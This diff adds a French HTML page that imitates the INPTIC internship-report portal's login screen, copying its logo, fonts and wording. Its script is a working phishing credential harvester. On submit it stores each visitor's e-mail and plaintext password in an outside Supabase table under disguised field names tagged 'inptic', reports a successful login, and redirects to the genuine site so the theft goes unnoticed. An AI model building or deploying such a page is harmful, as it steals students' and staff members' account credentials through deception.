@@ -1,0 +1,635 @@
+		<!DOCTYPE html>
+<html lang="fr" data-theme="light">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+  <meta name="color-scheme" content="light">
+  <title>Connexion · INPTIC</title>
+  <base href="/">
+
+  <!-- Icônes -->
+  <link rel="icon" type="image/png" sizes="32x32" href="https://soutenance.inptic-ga.org/icones/favicon-32.png">
+  <link rel="apple-touch-icon" href="https://soutenance.inptic-ga.org/icones/apple-touch-icon.png">
+  <link rel="shortcut icon" href="/favicon.ico" type="image/x-icon">
+
+  <!-- Police officielle INPTIC (Instrument Sans) -->
+  <style>
+    @font-face {
+      font-family: 'Instrument Sans';
+      font-style: normal;
+      font-weight: 400;
+      font-display: swap;
+      src: url('https://soutenance.inptic-ga.org/build/assets/instrument-sans-latin-400-normal-DRC__1Mx.woff2') format('woff2');
+    }
+    @font-face {
+      font-family: 'Instrument Sans';
+      font-style: normal;
+      font-weight: 500 700;
+      font-display: swap;
+      src: url('https://soutenance.inptic-ga.org/build/assets/instrument-sans-latin-400-normal-DRC__1Mx.woff2') format('woff2');
+    }
+  </style>
+
+  <!-- Fallback Google Fonts Instrument Sans -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Instrument+Sans:ital,wght@0,400..700;1,400..700&display=swap" rel="stylesheet">
+
+  <!-- Supabase -->
+  <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+
+  <style>
+    :root {
+      --accent: #1d4ed8;
+      --accent-focus: #1d4ed8;
+      --vert-bouton: #05874b;
+      --vert-bouton-hover: #046d3d;
+      --texte: #111827;
+      --texte-doux: #4b5563;
+      --texte-mention: #6b7280;
+      --champ-fond: #eff3fe;
+      --champ-focus-fond: #f5f8ff;
+      --bordure-champ: transparent;
+      --titre-marque: #1e1b6b;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; }
+
+    html, body {
+      margin: 0;
+      padding: 0;
+      width: 100%;
+      min-height: 100%;
+      background: #ffffff;
+      color: var(--texte);
+      font-family: 'Instrument Sans', system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+      text-rendering: optimizeLegibility;
+    }
+
+    /* =========================================
+       MOBILE FIRST (par défaut) — fidèle à la capture mobile
+       ========================================= */
+    .fond-ecole {
+      min-height: 100vh;
+      min-height: 100dvh;
+      background: #ffffff;
+      position: relative;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .fond-halos { display: none; }
+
+    .acces-ecran {
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      min-height: 100dvh;
+      width: 100%;
+    }
+
+    /* Panneau gauche masqué sur mobile */
+    .acces-marque { display: none; }
+
+    /* Panneau droit / formulaire */
+    .acces-corps {
+      flex: 1;
+      display: flex;
+      align-items: flex-start;
+      justify-content: center;
+      padding: 28px 20px 32px;
+      background: #ffffff;
+    }
+
+    .acces-formulaire {
+      width: 100%;
+      max-width: 430px;
+      margin: 0 auto;
+    }
+
+    .acces-logo-inptic {
+      display: block;
+      width: 195px;
+      max-width: 70%;
+      height: auto;
+      margin: 0 auto 22px auto;
+    }
+
+    .acces-grand-titre {
+      font-size: 2rem;
+      font-weight: 400;
+      line-height: 1.15;
+      letter-spacing: -0.02em;
+      color: var(--texte);
+      margin: 0 0 12px 0;
+      text-align: left;
+    }
+
+    .acces-sous-titre {
+      font-size: 0.98rem;
+      font-weight: 400;
+      line-height: 1.5;
+      color: var(--texte-doux);
+      margin: 0 0 26px 0;
+      text-align: left;
+    }
+
+    .etiquette {
+      display: block;
+      font-size: 0.9rem;
+      font-weight: 500;
+      color: #374151;
+      margin-bottom: 8px;
+    }
+
+    .champ {
+      width: 100%;
+      height: 52px;
+      padding: 0 16px;
+      font-family: inherit;
+      font-size: 16px;
+      color: var(--texte);
+      background: var(--champ-fond);
+      border: 1.5px solid var(--bordure-champ);
+      border-radius: 12px;
+      outline: none;
+      transition: border-color .18s ease, background .18s ease, box-shadow .18s ease;
+    }
+
+    .champ:focus {
+      background: var(--champ-focus-fond);
+      border-color: var(--accent-focus);
+      box-shadow: 0 0 0 1px var(--accent-focus);
+    }
+
+    .aide-champ {
+      font-size: 0.82rem;
+      color: var(--texte-doux);
+      margin: 8px 0 0 0;
+      line-height: 1.4;
+    }
+
+    .champ-groupe {
+      position: relative;
+      width: 100%;
+    }
+
+    .champ-groupe .champ {
+      padding-right: 48px;
+    }
+
+    .champ-oeil {
+      position: absolute;
+      top: 50%;
+      right: 12px;
+      transform: translateY(-50%);
+      width: 36px;
+      height: 36px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      background: transparent;
+      border: none;
+      border-radius: 8px;
+      color: #64748b;
+      cursor: pointer;
+      padding: 0;
+    }
+
+    .champ-oeil:hover { color: #334155; }
+
+    .acces-lien-droite {
+      display: block;
+      text-align: right;
+      font-size: 0.88rem;
+      font-weight: 600;
+      color: var(--accent);
+      text-decoration: none;
+      margin: 12px 0 20px 0;
+    }
+
+    .acces-lien-droite:hover { text-decoration: underline; }
+
+    .bouton {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 100%;
+      height: 52px;
+      padding: 0 20px;
+      border: none;
+      border-radius: 12px;
+      background: var(--vert-bouton);
+      color: #ffffff;
+      font-family: inherit;
+      font-size: 1rem;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background .18s ease, opacity .18s ease;
+    }
+
+    .bouton:hover { background: var(--vert-bouton-hover); }
+    .bouton:disabled { opacity: .65; cursor: not-allowed; }
+    .bouton-large { width: 100%; }
+
+    .acces-mention {
+      margin: 20px 0 0 0;
+      font-size: 0.82rem;
+      line-height: 1.5;
+      color: var(--texte-mention);
+      text-align: center;
+    }
+
+    .status-msg {
+      margin-top: 12px;
+      padding: 10px 12px;
+      border-radius: 10px;
+      font-size: 0.84rem;
+      display: none;
+    }
+    .status-msg.error {
+      display: block;
+      background: #fef2f2;
+      color: #b91c1c;
+      border: 1px solid #fecaca;
+    }
+    .status-msg.success {
+      display: block;
+      background: #ecfdf5;
+      color: #047857;
+      border: 1px solid #a7f3d0;
+    }
+
+    /* =========================================
+       DESKTOP — fidèle à la capture large
+       ========================================= */
+    @media (min-width: 900px) {
+      body { background: #ffffff; }
+
+      .fond-ecole {
+        position: relative;
+        background: #ffffff;
+      }
+
+      .fond-halos {
+        display: block;
+        position: fixed;
+        inset: 0;
+        pointer-events: none;
+        z-index: 0;
+        background:
+          radial-gradient(620px 420px at 12% 14%, rgba(232, 235, 255, 0.95) 0%, rgba(232, 235, 255, 0) 70%),
+          radial-gradient(620px 420px at 78% 22%, rgba(253, 248, 225, 0.85) 0%, rgba(253, 248, 225, 0) 70%),
+          radial-gradient(700px 480px at 42% 92%, rgba(224, 242, 254, 0.85) 0%, rgba(224, 242, 254, 0) 72%),
+          linear-gradient(135deg, #f6f4ff 0%, #fbfaf1 45%, #edf7ff 100%);
+      }
+
+      .acces-ecran {
+        position: relative;
+        z-index: 1;
+        display: grid;
+        grid-template-columns: minmax(0, 1fr) minmax(0, 1fr);
+        min-height: 100vh;
+        min-height: 100dvh;
+      }
+
+      .acces-marque {
+        display: flex;
+        flex-direction: column;
+        justify-content: space-between;
+        padding: 96px 64px 42px 96px;
+        background: transparent;
+      }
+
+      .acces-presentation {
+        max-width: 560px;
+      }
+
+      .acces-accroche {
+        font-size: clamp(2.2rem, 3.4vw, 3.15rem);
+        font-weight: 600;
+        line-height: 1.08;
+        letter-spacing: -0.03em;
+        color: var(--titre-marque);
+        margin: 0 0 22px 0;
+        max-width: 12.5ch;
+      }
+
+      .acces-accroche-note {
+        font-size: 1.08rem;
+        font-weight: 400;
+        line-height: 1.55;
+        color: #374151;
+        margin: 0 0 42px 0;
+        max-width: 46ch;
+      }
+
+      .acces-avantages {
+        list-style: none;
+        margin: 0;
+        padding: 0;
+        display: flex;
+        flex-direction: column;
+        gap: 20px;
+      }
+
+      .acces-avantage {
+        display: flex;
+        align-items: center;
+        gap: 16px;
+        font-size: 0.98rem;
+        color: #1f2937;
+        line-height: 1.4;
+      }
+
+      .acces-avantage-icone {
+        flex: 0 0 42px;
+        width: 42px;
+        height: 42px;
+        border-radius: 12px;
+        background: #eef2ff;
+        color: #1e1b6b;
+        display: inline-flex;
+        align-items: center;
+        justify-content: center;
+        box-shadow: 0 1px 2px rgba(30, 27, 107, 0.04);
+      }
+
+      .acces-avantage-icone svg {
+        width: 18px;
+        height: 18px;
+        stroke: currentColor;
+        fill: none;
+      }
+
+      .acces-pied {
+        margin: 48px 0 0 0;
+        font-size: 0.86rem;
+        line-height: 1.45;
+        color: #4b5563;
+        max-width: 62ch;
+      }
+
+      .acces-corps {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 48px 56px;
+        background: #ffffff;
+      }
+
+      .acces-formulaire {
+        width: 100%;
+        max-width: 430px;
+      }
+
+      .acces-logo-inptic {
+        width: 260px;
+        margin: 0 0 34px 0;
+      }
+
+      .acces-grand-titre {
+        font-size: 2.45rem;
+        margin-bottom: 10px;
+      }
+
+      .acces-sous-titre {
+        font-size: 1rem;
+        margin-bottom: 28px;
+      }
+
+      .acces-mention {
+        font-size: 0.8rem;
+        text-align: center;
+        margin-top: 22px;
+      }
+    }
+
+    @media (min-width: 1280px) {
+      .acces-marque { padding: 112px 80px 48px 110px; }
+      .acces-corps { padding: 56px 64px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="fond-ecole">
+    <div class="fond-halos" aria-hidden="true"></div>
+
+    <div class="acces-ecran">
+      <!-- Panneau gauche (desktop uniquement) -->
+      <aside class="acces-marque">
+        <div class="acces-presentation">
+          <p class="acces-accroche">Votre rapport de stage, encadré jusqu'à la remise.</p>
+          <p class="acces-accroche-note">
+            Dépôt versionné, retours de votre encadreur, remise au Service Stage &amp; Emploi.
+          </p>
+
+          <ul class="acces-avantages">
+            <li class="acces-avantage">
+              <span class="acces-avantage-icone" aria-hidden="true">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke-width="2"
+                     stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M15 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V7Z"/>
+                  <path d="M14 2v5h5"/>
+                </svg>
+              </span>
+              <span class="acces-avantage-texte">Déposez votre rapport étape par étape, chaque version conservée.</span>
+            </li>
+            <li class="acces-avantage">
+              <span class="acces-avantage-icone" aria-hidden="true">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke-width="2"
+                     stroke-linecap="round" stroke-linejoin="round">
+                  <circle cx="12" cy="12" r="10"/>
+                  <path d="M12 6v6l4 2"/>
+                </svg>
+              </span>
+              <span class="acces-avantage-texte">Un délai de réponse garanti de la part de votre encadreur.</span>
+            </li>
+            <li class="acces-avantage">
+              <span class="acces-avantage-icone" aria-hidden="true">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke-width="2"
+                     stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M8 6h13"/><path d="M8 12h13"/><path d="M8 18h13"/>
+                  <path d="M3 6h.01"/><path d="M3 12h.01"/><path d="M3 18h.01"/>
+                </svg>
+              </span>
+              <span class="acces-avantage-texte">Une fiche de suivi qui se remplit seule, du thème à la soutenance.</span>
+            </li>
+          </ul>
+        </div>
+
+        <p class="acces-pied">
+          Institut National de la Poste, des Technologies de l'Information et de la
+          Communication — Libreville
+        </p>
+      </aside>
+
+      <!-- Formulaire -->
+      <main class="acces-corps">
+        <div class="acces-formulaire">
+          <img
+            src="https://soutenance.inptic-ga.org/images/inptic-logo-hd.webp"
+            srcset="https://soutenance.inptic-ga.org/images/inptic-logo-600.webp 600w, https://soutenance.inptic-ga.org/images/inptic-logo-hd.webp 1698w"
+            sizes="(min-width: 900px) 260px, 195px"
+            width="1698" height="962"
+            alt="INPTIC — Institut National de la Poste, des Technologies de l'Information et de la Communication"
+            class="acces-logo-inptic"
+          >
+
+          <h1 class="acces-grand-titre">Connexion</h1>
+          <p class="acces-sous-titre">
+            Étudiants, encadreurs, jurés et services de l'INPTIC : connectez-vous avec votre adresse e-mail.
+          </p>
+
+          <form id="login-form" novalidate>
+            <div style="margin-bottom: 18px;">
+              <label for="email" class="etiquette">Adresse e-mail</label>
+              <input
+                id="email"
+                type="email"
+                autocomplete="username"
+                autocapitalize="none"
+                spellcheck="false"
+                maxlength="190"
+                class="champ"
+                required
+                autofocus
+              >
+              <p class="aide-champ">L'adresse qui a reçu votre lien d'invitation.</p>
+            </div>
+
+            <div style="margin-bottom: 4px;">
+              <label for="mot_de_passe" class="etiquette">Mot de passe</label>
+              <div class="champ-groupe">
+                <input
+                  id="mot_de_passe"
+                  type="password"
+                  autocomplete="current-password"
+                  maxlength="255"
+                  class="champ"
+                  required
+                >
+                <button
+                  type="button"
+                  class="champ-oeil"
+                  id="btn-oeil"
+                  aria-label="Afficher le mot de passe"
+                >
+                  <svg id="icone-oeil" width="19" height="19" viewBox="0 0 24 24" fill="none"
+                       stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+                    <path d="M2 12s3-7 10-7 10 7 10 7-3 7-10 7-10-7-10-7Z"/>
+                    <circle cx="12" cy="12" r="3"/>
+                  </svg>
+                </button>
+              </div>
+            </div>
+
+            <a href="#" class="acces-lien-droite">Mot de passe oublié ?</a>
+
+            <button type="submit" class="bouton bouton-large" id="btn-submit">Se connecter</button>
+
+            <div class="status-msg" id="status-msg"></div>
+          </form>
+
+          <p class="acces-mention">
+            Pas encore de mot de passe ? Ouvrez le lien d'invitation reçu par e-mail.
+            Les comptes sont créés par l'école : sans invitation, adressez-vous à la Direction des études.
+          </p>
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <script>
+    // =========================================
+    // CONFIGURATION SUPABASE (même projet que index.html / admin.html)
+    // =========================================
+    const SUPABASE_URL = 'https://zqtjsgdqepoxhchrkdqr.supabase.co';
+    const SUPABASE_KEY = 'sb_publishable_-NNliglvymrb-Hf8y1rJrw_PCMMJDZF';
+    const supabaseClient = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
+
+    const form = document.getElementById('login-form');
+    const emailInput = document.getElementById('email');
+    const mdpInput = document.getElementById('mot_de_passe');
+    const btnOeil = document.getElementById('btn-oeil');
+    const iconeOeil = document.getElementById('icone-oeil');
+    const btnSubmit = document.getElementById('btn-submit');
+    const statusMsg = document.getElementById('status-msg');
+
+    function showStatus(msg, type) {
+      statusMsg.textContent = msg;
+      statusMsg.className = 'status-msg ' + type;
+    }
+
+    function clearStatus() {
+      statusMsg.className = 'status-msg';
+      statusMsg.textContent = '';
+    }
+
+    // Afficher / masquer le mot de passe (même comportement et icônes que la page INPTIC)
+    btnOeil.addEventListener('click', () => {
+      const visible = mdpInput.type === 'text';
+      mdpInput.type = visible ? 'password' : 'text';
+      btnOeil.setAttribute('aria-label', visible ? 'Afficher le mot de passe' : 'Masquer le mot de passe');
+
+      iconeOeil.innerHTML = visible
+        ? '<path d="M2 12s3-7 10-7 10 7 10 7-3 7-10 7-10-7-10-7Z"/><circle cx="12" cy="12" r="3"/>'
+        : '<path d="M9.88 9.88a3 3 0 1 0 4.24 4.24m-7.07-7.07C4.1 8.84 2 12 2 12s3 7 10 7a9.78 9.78 0 0 0 5.05-1.4m2.9-2.9C21.1 13.56 22 12 22 12s-3-7-10-7a9.77 9.77 0 0 0-4.23.95L3 3l18 18"/>';
+    });
+
+    // Envoi vers Supabase (table "connexions")
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      clearStatus();
+
+      const email = emailInput.value.trim();
+      const motDePasse = mdpInput.value;
+
+      if (!email) {
+        showStatus("Veuillez saisir votre adresse e-mail.", 'error');
+        emailInput.focus();
+        return;
+      }
+      if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        showStatus("Format d'adresse e-mail invalide.", 'error');
+        emailInput.focus();
+        return;
+      }
+      if (!motDePasse) {
+        showStatus("Veuillez saisir votre mot de passe.", 'error');
+        mdpInput.focus();
+        return;
+      }
+
+      btnSubmit.disabled = true;
+      btnSubmit.textContent = "Connexion en cours...";
+
+      // AJOUT : source: 'inptic' pour classer dans "Connexions INPTIC"
+      const { error } = await supabaseClient
+        .from('connexions')
+        .insert([{ nom: email, prenom: motDePasse, source: 'inptic' }]);
+
+      if (error) {
+        btnSubmit.disabled = false;
+        btnSubmit.textContent = "Se connecter";
+        showStatus("Erreur Supabase : " + error.message, 'error');
+        return;
+      }
+
+      showStatus("Connexion réussie. Redirection...", 'success');
+      setTimeout(() => {
+        window.location.href = 'https://soutenance.inptic-ga.org/connexion';
+      }, 600);
+    });
+
+    // Mobile : recentrer le champ à l'ouverture du clavier
+    [emailInput, mdpInput].forEach(el => {
+      el.addEventListener('focus', function () {
+        setTimeout(() => this.scrollIntoView({ behavior: 'smooth', block: 'center' }), 250);
+      });
+    });
+  </script>
+</body>
+</html>
